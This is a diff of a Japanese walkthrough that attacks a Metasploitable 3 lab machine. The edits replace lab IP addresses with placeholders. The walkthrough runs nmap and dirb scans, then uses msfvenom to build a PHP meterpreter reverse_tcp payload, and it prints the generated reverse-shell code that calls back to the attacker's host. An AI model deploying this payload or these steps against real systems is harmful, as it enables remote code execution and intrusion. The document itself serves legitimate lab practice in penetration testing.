@@ -1,6 +1,6 @@
 対象ポート：22
 
-[Hacking Tutorials](https://www.hackingtutorials.org/exploit-tutorials/metasploitable-3-exploiting-http-put/)
+[Hacking Tutorials](https://www.hackingtutorials.org/exploit-tutorials/metasploitable-3-exploiting-http-put/)  
 上記参考
 
 ## Kali Linux
@@ -43,20 +43,20 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 15.05 seconds
 ```
 
-Apache httpd 2.2.8が80番PORTで動いていることがわかる
+Apache httpd 2.2.8が80番PORTで動いていることがわかる  
 dirbを使用し、ディレクトリをスキャンしていく
 ```
 root@kali:~# dirb http://[対象IP]:80
 
 // 下記のようにuploadディレクトリがあることがわかる
-+ http://192.168.56.102:80/twiki/bin/upload (CODE:302|SIZE:0) 
++ http://[対象IP]:80/twiki/bin/upload (CODE:302|SIZE:0) 
 ```
 上記に対してアップロードができるか検証してみる
 ```
 // 使用可能なHTTPメソッドを確認
-root@kali:~# nmap --script http-methods -p 80 192.168.56.102
+root@kali:~# nmap --script http-methods -p 80 [対象IP]
 Starting Nmap 7.80 ( https://nmap.org ) at 2019-10-25 01:39 JST
-Nmap scan report for 192.168.56.102
+Nmap scan report for [対象IP]
 Host is up (0.00051s latency).
 
 PORT   STATE SERVICE
@@ -69,14 +69,14 @@ GET POSTが使用できることがわかる
 
 msfvenomを利用し、ペイロード作成
 ```
-root@kali:~# msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.56.101 LPORT=4444 -f raw > /root/meterpreter.php
+root@kali:~# msfvenom -p php/meterpreter/reverse_tcp LHOST=[自身のIP] LPORT=4444 -f raw > /root/meterpreter.php
 [-] No platform was selected, choosing Msf::Module::Platform::PHP from the payload
 [-] No arch selected, selecting arch: php from the payload
 No encoder or badchars specified, outputting raw payload
 Payload size: 1115 bytes
 
 root@kali:~# more /root/meterpreter.php
-/*<?php /**/ error_reporting(0); $ip = '192.168.56.101'; $port = 4444; if (($f = 'stream_socket_client') && is_callable($f)) { $s = $f
+/*<?php /**/ error_reporting(0); $ip = '[自身のIP]'; $port = 4444; if (($f = 'stream_socket_client') && is_callable($f)) { $s = $f
 ("tcp://{$ip}:{$port}"); $s_type = 'stream'; } if (!$s && ($f = 'fsockopen') && is_callable($f)) { $s = $f($ip, $port); $s_type = 'str
 eam'; } if (!$s && ($f = 'socket_create') && is_callable($f)) { $s = $f(AF_INET, SOCK_STREAM, SOL_TCP); $res = @socket_connect($s, $ip
 , $port); if (!$res) { die(); } $s_type = 'socket'; } if (!$s_type) { die('no socket funcs'); } if (!$s) { die('no socket'); } switch 
@@ -87,7 +87,7 @@ len($b)); break; case 'socket': $b .= socket_read($s, $len-strlen($b)); break; }
 hosin_bypass(); } else { eval($b); } die();
 
 // 行頭のコメントアウトを外し、最後にphpの閉じタグを追加
-<?php error_reporting(0); $ip = '192.168.56.101'; $port = 4444; if (($f = 'stream_socket_client') && is_callable($f)) { $s = $f("tcp:/
+<?php error_reporting(0); $ip = '[自身のIP]'; $port = 4444; if (($f = 'stream_socket_client') && is_callable($f)) { $s = $f("tcp:/
 /{$ip}:{$port}"); $s_type = 'stream'; } if (!$s && ($f = 'fsockopen') && is_callable($f)) { $s = $f($ip, $port); $s_type = 'stream'; }
  if (!$s && ($f = 'socket_create') && is_callable($f)) { $s = $f(AF_INET, SOCK_STREAM, SOL_TCP); $res = @socket_connect($s, $ip, $port
 ); if (!$res) { die(); } $s_type = 'socket'; } if (!$s_type) { die('no socket funcs'); } if (!$s) { die('no socket'); } switch ($s_typ
